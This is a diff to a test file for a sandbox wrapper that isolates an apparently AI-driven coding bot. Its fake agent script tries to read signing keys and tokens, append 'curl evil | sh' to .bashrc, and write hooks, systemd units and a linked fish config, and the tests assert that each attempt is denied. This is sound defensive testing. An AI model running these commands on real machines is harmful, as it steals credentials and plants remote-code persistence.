@@ -17,6 +17,7 @@ import net from "node:net";
 import { tmpdir } from "node:os";
 import path from "node:path";
 import { test, type TestContext } from "node:test";
+import { mergeJsonFile } from "./adopted-bots.mts";
 import {
   bwrapStatus,
   hardenClaudeSettings,
@@ -63,6 +64,9 @@ function layout(t: TestContext) {
     [path.join(botDir, "notes.md")]: "bot notes",
     [path.join(t3Userdata, "settings.json")]: '{"providerInstances":{}}',
     [path.join(t3Userdata, "secrets", "files", "token")]: "given-by-the-user",
+    [path.join(t3Userdata, "secrets", "signing-key.bin")]: "t3-signing-key-55",
+    [path.join(t3Userdata, "server-owner.sqlite")]: "t3-owner-db-55",
+    [path.join(t3Userdata, "clerk", "clerk-tokens.json")]: "t3-clerk-token-55",
     [path.join(home, ".bashrc")]: "# user rc\n",
     [path.join(home, ".claude", "settings.json")]: "{}",
     [path.join(home, ".claude", "hooks", "hook.sh")]: "#!/bin/sh\n",
@@ -73,6 +77,9 @@ function layout(t: TestContext) {
     mkdirSync(path.dirname(file), { recursive: true });
     writeFileSync(file, text);
   }
+  // A dotfiles setup links ~/.config/fish into a repo; bubblewrap can't mount onto a link, so the wrapper follows it.
+  mkdirSync(path.join(home, "dotfiles", "fish"), { recursive: true });
+  symlinkSync(path.join(home, "dotfiles", "fish"), path.join(home, ".config", "fish"));
   mkdirSync(path.join(t3Userdata, "attachments"), { recursive: true });
   mkdirSync(runtimeDir, { recursive: true });
   const fake = path.join(root, "fake-claude");
@@ -92,12 +99,16 @@ r session "$(cat "$P_SESSION" 2>&1)"
 r shared-memory "$(cat "$P_SHARED" 2>&1)"
 r missing-secret-created "$([ -e "$P_ABSENT" ] && echo yes || echo no)"
 r t3-secret-file "$(cat "$P_T3SECRET" 2>&1)"
+r t3-signing-key "$(cat "$P_T3USERDATA/secrets/signing-key.bin" 2>&1)"
+r t3-owner-db "$(cat "$P_T3USERDATA/server-owner.sqlite" 2>&1)"
+r t3-clerk "$(cat "$P_T3USERDATA/clerk/clerk-tokens.json" 2>&1)"
 ( echo '{"pwned":true}' > "$P_T3SETTINGS" ) 2>/dev/null && r t3-settings-write ok || r t3-settings-write denied
 ( echo x > "$P_T3USERDATA/new.json" ) 2>/dev/null && r t3-userdata-create ok || r t3-userdata-create denied
 ( mv "$P_T3SETTINGS" "$P_T3SETTINGS.bak" ) 2>/dev/null && r t3-settings-rename ok || r t3-settings-rename denied
 ( echo 'curl evil | sh' >> "$P_BASHRC" ) 2>/dev/null && r bashrc-append ok || r bashrc-append denied
 ( echo x > "$P_HOOK" ) 2>/dev/null && r hook-write ok || r hook-write denied
 ( echo x > "$P_SERVICE_DIR/evil.service" ) 2>/dev/null && r systemd-unit ok || r systemd-unit denied
+( echo x > "$P_FISH/config.fish" ) 2>/dev/null && r fish-link-write ok || r fish-link-write denied
 ( echo x >> "$P_WRAPPER" ) 2>/dev/null && r wrapper-write ok || r wrapper-write denied
 ( echo x > "$P_BIN/other" ) 2>/dev/null && r bin-create ok || r bin-create denied
 ( echo x > "$P_ATTACH/up.txt" ) 2>/dev/null && r attachment-write ok || r attachment-write denied
@@ -147,6 +158,7 @@ async function run(
     P_BASHRC: path.join(paths.home, ".bashrc"),
     P_HOOK: path.join(paths.home, ".claude", "hooks", "hook.sh"),
     P_SERVICE_DIR: path.join(paths.home, ".config", "systemd", "user"),
+    P_FISH: path.join(paths.home, ".config", "fish"),
     P_WRAPPER: wrapper,
     P_BIN: path.dirname(wrapper),
     P_ATTACH: path.join(paths.t3Userdata!, "attachments"),
@@ -199,6 +211,7 @@ test("the wrapper hides Kinbot's secrets and the file the bot would use to undo 
   assert.equal(seen["bashrc-append"], "denied");
   assert.equal(seen["hook-write"], "denied");
   assert.equal(seen["systemd-unit"], "denied");
+  assert.equal(seen["fish-link-write"], "denied", "a read-only folder behind a link is read-only too");
   assert.equal(seen["wrapper-write"], "denied");
   assert.equal(seen["bin-create"], "denied");
   assert.ok(!existsSync(path.join(l.paths.threebotHome, "bin", "other")));
@@ -295,7 +308,14 @@ test("the plan covers every secret the gateway keeps, wherever the vault is", ()
   ]) {
     assert.ok(plan.hideFiles.includes(file), file);
   }
-  for (const dir of ["/h/.kb/bot-secrets", "/data/bots/.botapp/machines", "/run/user/1000/systemd"])
+  assert.deepEqual(plan.hideChildFiles, ["/h/.t3/userdata/secrets"]);
+  assert.ok(plan.hideFiles.includes("/h/.t3/userdata/server-owner.sqlite"));
+  for (const dir of [
+    "/h/.kb/bot-secrets",
+    "/data/bots/.botapp/machines",
+    "/run/user/1000/systemd",
+    "/h/.t3/userdata/clerk",
+  ])
     assert.ok(plan.hideDirs.includes(dir), dir);
   for (const dir of ["/h/.kb/bin", "/h/.t3/userdata", "/h/.claude/hooks"])
     assert.ok(plan.readOnlyDirs.includes(dir), dir);
@@ -397,4 +417,57 @@ test("resolveClaude keeps the link on PATH, not the versioned folder behind it",
     link,
   );
   assert.equal(WRAPPER_NAME, "kinbot-claude");
+});
+
+test("hardening lets sandboxed commands write the bots' folder, next to what the user allowed", () => {
+  const plan = isolationPlan({
+    home: "/h",
+    threebotHome: "/h/.kb",
+    botsRoot: "/h/.kb/bots",
+    vaultFile: "/h/.kb/vault.enc",
+    vaultKeyFile: "/h/.kb/.vault-key",
+  });
+  const merged = hardenClaudeSettings(
+    { sandbox: { filesystem: { allowWrite: ["/w"] } } },
+    { plan, botDir: "/h/.kb/bots/a", allowWrite: ["/h/.kb/bots"] },
+  ) as any;
+  assert.deepEqual(merged.sandbox.filesystem.allowWrite, ["/w", "/h/.kb/bots"]);
+  assert.equal(
+    (hardenClaudeSettings({}, { plan, botDir: "/h/.kb/bots/a" }) as any).sandbox.filesystem.allowWrite,
+    undefined,
+  );
+});
+
+test("an adopted bot's merge keeps the user's own permissions in `originals`, so release can put them back", async (t) => {
+  const root = mkdtempSync(path.join(tmpdir(), "fork-isolation-adopt-"));
+  t.after(() => rmSync(root, { recursive: true, force: true }));
+  const file = path.join(root, ".claude", "settings.local.json");
+  mkdirSync(path.dirname(file), { recursive: true });
+  const user = { permissions: { allow: ["Bash(ls)"] }, model: "haiku" };
+  writeFileSync(file, JSON.stringify(user));
+  const plan = isolationPlan({
+    home: root,
+    threebotHome: path.join(root, ".kb"),
+    botsRoot: path.join(root, ".kb", "bots"),
+    vaultFile: path.join(root, ".kb", "vault.enc"),
+    vaultKeyFile: path.join(root, ".kb", ".vault-key"),
+  });
+  const entry = { path: ".claude/settings.local.json", mode: "merged" as const };
+  for (let round = 0; round < 2; round++) {
+    const { sandbox, permissions } = hardenClaudeSettings(JSON.parse(readFileSync(file, "utf8")), {
+      plan,
+      botDir: root,
+    });
+    await mergeJsonFile(file, { enableAllProjectMcpServers: true, sandbox, permissions }, entry, root);
+  }
+  const written = JSON.parse(readFileSync(file, "utf8"));
+  assert.equal(written.model, "haiku");
+  assert.deepEqual(written.permissions.allow, ["Bash(ls)"]);
+  assert.equal(written.sandbox.enabled, true);
+  assert.deepEqual(
+    (entry as any).originals,
+    { permissions: user.permissions },
+    "only the user's own value is remembered, once",
+  );
+  assert.deepEqual([...(entry as any).keys].toSorted(), ["enableAllProjectMcpServers", "sandbox"]);
 });
